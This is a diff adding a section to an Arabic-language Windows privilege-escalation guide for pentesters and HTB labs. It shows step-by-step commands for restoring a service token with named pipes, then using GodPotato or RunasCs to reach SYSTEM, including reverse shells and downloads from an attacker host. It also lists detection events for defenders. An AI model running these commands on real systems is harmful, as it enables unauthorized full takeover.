@@ -988,13 +988,108 @@ whoami /priv              # دلوقتي SeImpersonatePrivilege ظاهر
 
 من هنا إنت في سيناريو SeImpersonate العادي: اختار الـ Potato المناسب لإصدار الويندوز من الجدول اللي فوق.
 
-⚠️ **حدود السيناريو:** FullPowers معمول لـ `LOCAL SERVICE` و `NETWORK SERVICE` بس. مش ليوزر عادي، لأن الـ task بترجّع اللي الحساب أصلًا من حقه ومبتزودش عليه. ولو الأداة فشلت، شوف الأول الحساب يقدر يسجّل task ولا لأ.
+⚠️ **حدود السيناريو:** FullPowers معمول لـ `LOCAL SERVICE` و `NETWORK SERVICE` بس. لو الخدمة شغالة بحساب domain زي `svc_sql`، روح للسيناريو اللي بعده. مش ليوزر عادي، لأن الـ task بترجّع اللي الحساب أصلًا من حقه ومبتزودش عليه. ولو الأداة فشلت، شوف الأول الحساب يقدر يسجّل task ولا لأ.
 
 🕵️ **OPSEC:** 🟡 لو عملتها يدوي ومسحت الـ task، و🔴 لو نزّلت FullPowers و Potato على الـ disk لأنهم أدوات معروفة. إنشاء الـ task بيتسجل كـ **4698** ومسحها **4699** (لو auditing الـ Other Object Access Events شغال)، وكمان **106** و **141** في `Microsoft-Windows-TaskScheduler/Operational`. وللـ blue team: حساب service بيسجّل task لنفسه وبعدها يظهر process كـ SYSTEM حاجة تستاهل alert.
 
 > 🧪 **مثال تطبيقي:** ثغرة في خدمة UPnP Device Host (`upnphost`) ادّتنا shell كـ `nt authority\local service` ← `whoami /priv` فيه `SeChangeNotifyPrivilege` و `SeCreateGlobalPrivilege` بس ← `FullPowers.exe -c "C:\Users\Public\nc64.exe <IP> <PORT> -e cmd" -z` ← shell جديد فيه `SeImpersonatePrivilege  Enabled` ← `GodPotato-NET4.exe -cmd "cmd /c whoami"` ← `nt authority\system`.
 
 🔗 **المصادر:** [FullPowers (itm4n)](https://github.com/itm4n/FullPowers)، [Give Me Back My Privileges! Please? (itm4n)](https://itm4n.github.io/localservice-privileges/)، [HackTricks – Abusing Tokens](https://hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens.html)
+
+---
+
+## سيناريو: MSSQL بحساب domain و Restricted Token ← استرجاع الـ Token بـ Named Pipe ← GodPotato
+
+[![GitHub](https://img.shields.io/badge/GitHub-googleprojectzero%2FNtObjectManager-181717?logo=github)](https://github.com/googleprojectzero/sandbox-attacksurface-analysis-tools)
+[![GitHub](https://img.shields.io/badge/GitHub-BeichenDream%2FGodPotato-181717?logo=github)](https://github.com/BeichenDream/GodPotato)
+
+📌 **الموقف:** خدت shell من `xp_cmdshell`، والـ MSSQL شغال بـ **حساب domain** زي `<DOMAIN>\svc_sql`، و `whoami /priv` مفيهوش SeImpersonatePrivilege. الخدمة شغالة بـ token متفلتر زي السيناريو اللي فات، بس FullPowers مش هينفع هنا لأنه معمول للحسابين المدمجين بس.
+
+**أستخدم إيه إمتى؟**
+
+| الحساب اللي معاك | SeImpersonate في `whoami /priv` | الطريقة |
+|---|---|---|
+| أي service account | موجود (حتى لو `Disabled`) | Potato على طول |
+| `LOCAL SERVICE` / `NETWORK SERVICE` | مش موجود | FullPowers أو scheduled task (السيناريو اللي فات) |
+| حساب domain لخدمة (زي `svc_sql`) | مش موجود | استرجاع الـ token بـ named pipe (السيناريو ده) |
+| حساب domain لخدمة ومعاك الباسورد | مش موجود | RunasCs بـ logon type 5 (آخر السيناريو) |
+
+📌 **ليه بتنفع:** لما الخدمة بتبدأ، ويندوز بيعمل logon session للحساب، و **LSASS** بيحتفظ بأول token اتعمل فيها. الـ token ده هو الأصلي قبل الفلترة. لما تفتح named pipe عن طريق `\\localhost\pipe\...` الاتصال بيعدّي على **SMB**، والـ SMB client شغال في الـ kernel وبيعمل authentication بالـ token المحفوظ للـ session، مش بالـ token بتاع الـ process بتاعك. فلما الـ pipe بتاعك يعمل impersonate للـ client، بتاخد الـ token الأصلي.
+
+```mermaid
+flowchart TD
+    A[Shell بحساب svc_sql<br/>token متفلتر] --> B[اعمل named pipe واستنى اتصال]
+    B --> C["افتحه من localhost عن طريق SMB"]
+    C --> D[الـ kernel بيستخدم الـ token الأصلي<br/>المحفوظ في LSASS]
+    D --> E[Impersonate للـ client<br/>= token فيه SeImpersonate]
+    E --> F[شغّل GodPotato بالـ token ده]
+    F --> S[NT AUTHORITY\SYSTEM]
+```
+
+#### 1) جهّز الـ module على جهازك وانقله
+
+```powershell
+# على جهازك في pwsh
+Save-Module -Name NtObjectManager -Path .
+Compress-Archive -Path ./NtObjectManager/* -DestinationPath ./NtObjectManager.zip
+```
+
+```powershell
+# على الضحية
+cd C:\ProgramData
+iwr http://<ATTACKER_IP>/NtObjectManager.zip -OutFile NtObjectManager.zip
+Expand-Archive NtObjectManager.zip -DestinationPath .
+cd .\<VERSION>            # فولدر باسم الإصدار، مثلًا 2.0.1
+Import-Module .\NtObjectManager.psm1
+```
+
+#### 2) هات الـ token الأصلي
+
+```powershell
+$pipe = New-NtNamedPipeFile \\.\pipe\<PIPE_NAME> -Win32Path
+$job = Start-Job { $pipe.Listen() }
+
+# لازم localhost عشان الاتصال يعدّي على SMB
+$file = Get-NtFile \\localhost\pipe\<PIPE_NAME> -Win32Path
+$token = Use-NtObject($pipe.Impersonate()) { Get-NtToken -Impersonation }
+
+# اتأكد إن SeImpersonatePrivilege موجود
+$token.Privileges | ft Name, Attributes, DisplayName
+```
+
+📌 **الشرح:** `New-NtNamedPipeFile` بيعمل الـ pipe، و`Start-Job` بيخليه يستنى في الخلفية عشان الـ shell ميقفش، و`Get-NtFile` هو الـ client اللي بيتصل. `Impersonate()` بينتحل الـ client، و`Get-NtToken -Impersonation` بياخد نسخة من الـ token. لو كتبت `\\.\pipe\` بدل `\\localhost\pipe\` في الاتصال، مش هيعدّي على SMB ومش هتاخد الـ token الأصلي.
+
+#### 3) جرّب الـ token وبعدين SYSTEM
+
+```powershell
+# الـ output مش بيظهر في الـ shell، فاكتبه في ملف
+New-Win32Process -CommandLine 'cmd.exe /c whoami /priv > C:\ProgramData\out.txt 2>&1' -Token $token
+type C:\ProgramData\out.txt
+
+# shell.ps1 = PowerShell reverse shell
+iwr http://<ATTACKER_IP>/GodPotato-NET4.exe -OutFile C:\ProgramData\gp.exe
+iwr http://<ATTACKER_IP>/shell.ps1 -OutFile C:\ProgramData\shell.ps1
+New-Win32Process -CommandLine 'C:\ProgramData\gp.exe -cmd "powershell -ep bypass -File C:\ProgramData\shell.ps1"' -Token $token
+```
+
+📌 **الشرح:** `New-Win32Process -Token` بيشغّل process جديد بالـ token الأصلي، والـ shell الأول بيفضل متفلتر. عشان كده GodPotato لازم يتشغّل من هنا بالـ `-Token`، مش من الـ shell مباشرةً. الـ reverse shell بيوصلك كـ `nt authority\system`.
+
+#### بديل: لو معاك باسورد الحساب
+
+```powershell
+.\RunasCs.exe <USER> <PASSWORD> "whoami /priv" --logon-type 5 --bypass-uac
+.\RunasCs.exe <USER> <PASSWORD> cmd.exe -r <IP>:<PORT> --logon-type 5 --bypass-uac
+```
+
+📌 **الشرح:** logon type 5 = **service logon**، فبيعمل logon session جديدة بـ token كامل من غير فلترة الخدمة. محتاج الحساب يكون عنده حق **Log on as a service** (`SeServiceLogonRight`)، وده طبيعي لحساب خدمة. الأداة: [RunasCs](https://github.com/antonioCoco/RunasCs).
+
+⚠️ **حدود السيناريو:** بترجّع اللي كان في الـ token الأصلي بس. لو الحساب أصلًا مالوش SeImpersonate، مش هتلاقيه. اتأكد من الخطوة 2 قبل ما تنزّل GodPotato.
+
+🕵️ **OPSEC:** 🟡 لخطوة الـ token لوحدها، و🔴 مع `xp_cmdshell` و GodPotato. اللي بيظهر: `sqlservr.exe` بيشغّل `cmd.exe` أو `powershell.exe` (**4688**)، وتحميل الـ module في ScriptBlock Logging (**4104**)، وإنشاء الـ pipe والاتصال بيه في Sysmon (**17** و **18**). وللـ blue team: أهم إشارة هي process ابن لـ `sqlservr.exe` وبعده process كـ SYSTEM.
+
+> 🧪 **مثال تطبيقي (HTB DarkZero):** shell كـ `svc_sql` من `xp_cmdshell` من غير SeImpersonate ← `Import-Module .\NtObjectManager.psm1` ← named pipe واتصال من `\\localhost\pipe\` ← الـ token الأصلي فيه `SeImpersonatePrivilege` ← `New-Win32Process` بيشغّل GodPotato بالـ token ده ← `nt authority\system`.
+
+🔗 **المصادر:** الخطوات من [HTB DarkZero (0xdf)](https://0xdf.gitlab.io/2026/04/04/htb-darkzero.html#shell-as-darkzero-extsvc_sql-on-dc02) و [HTB Signed (0xdf)](https://0xdf.gitlab.io/2026/02/07/htb-signed.html#via-seimpersonate-restoration)، وأصل الفكرة من [Sharing a Logon Session a Little Too Much (Tyranid's Lair)](https://www.tiraniddo.dev/2020/04/sharing-logon-session-little-too-much.html)
 
 ---
 
